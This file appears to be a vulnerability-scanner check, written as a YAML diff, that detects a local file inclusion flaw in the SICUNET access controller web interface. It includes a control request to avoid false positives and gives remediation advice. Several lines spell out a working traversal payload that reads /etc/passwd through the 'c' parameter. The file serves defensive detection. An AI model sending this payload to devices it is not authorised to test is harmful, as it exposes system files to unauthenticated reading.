@@ -1,0 +1,81 @@
+# SICUNET Access Controller — local file inclusion through the "c" parameter (no CVE)
+#
+# The web interface of the SICUNET access controller includes the file named by the "c" query parameter
+# and accepts ../ sequences and a trailing NUL byte, so any local file can be read.
+#
+# Detection (QoD 75, category file-read):
+#   GET /?c=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd%00 (raw HTTP/1.0, so the encoded path is sent verbatim)
+#   must return a passwd line "root:<x>:0:<gid>:". Control: the same request for a random non-existent
+#   file name must NOT return it, so a server that answers every request with the same text is not reported.
+# Read-only: one request names a public system file.
+#
+# Ported from OpenVAS/Greenbone NVT 2017/gb_sicunet_access_controller_mult_vuln.nasl (GPL-2.0-only).
+# Improvement: absent-file control request (the NASL has none).
+uid: 23664a8f-446a-4cdc-a127-2c88849df854
+name: "SICUNET Access Controller local file inclusion"
+description: |
+  The web interface of the SICUNET access controller reads the file named by the "c" parameter without
+  restricting the path, so an unauthenticated attacker can read arbitrary files such as /etc/passwd.
+
+  The test requests /?c= with a ../ traversal to /etc/passwd followed by a NUL byte and reports the device
+  when the reply contains a passwd entry for root. A second request naming a random file that does not exist is
+  sent as a control: a server that returns the same content for it is not reported. Nothing is changed on the target.
+cves: []
+severity: critical
+category: file-read
+confidence_base: 0.30
+tags: [sicunet, access-controller, lfi, path-traversal, file-read]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: gen
+    action: script
+    code: |
+      #{ nm: "noctis" + rand_hex(6) }
+    store_as: g
+
+  - id: probe
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /?c=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    timeout_secs: 10
+    store_as: p
+
+  - id: init-c
+    action: set_var
+    var_name: c
+    var_value: {connected: false, banner: ""}
+
+  - id: control
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /?c=..%2F..%2F..%2F..%2F..%2Fetc%2F{{g.nm}}%00 HTTP/1.0\r\nHost: {{target_host}}\r\n\r\n"
+    condition: "p.connected == true && type_of(p.banner) == \"string\" && egrep(\"root:[^:]*:0:[0-9]+:\", p.banner) != \"\""
+    timeout_secs: 10
+    store_as: c
+
+  - id: verdict
+    action: script
+    code: |
+      let pb = if type_of(p.banner) == "string" { p.banner } else { "" };
+      let cb = if type_of(c.banner) == "string" { c.banner } else { "" };
+      let re = "root:[^:]*:0:[0-9]+:";
+      #{ hit: egrep(re, pb) != "" && c.connected == true && egrep(re, cb) == "" }
+    store_as: res
+
+  - id: report
+    action: match
+    source: res.hit
+    pattern: "^true$"
+    condition: "res.hit"
+    on_match:
+      finding:
+        title: "SICUNET Access Controller local file inclusion"
+        description: "GET /?c=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd%00 returned a passwd entry for root, while the same request for a random non-existent file did not."
+        remediation: "Install the vendor firmware update and do not expose the device web interface to untrusted networks."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "GET /?c=..%2F..%2F..%2F..%2F..%2Fetc%2Fpasswd%00 returned a root passwd entry"
+      stop: true
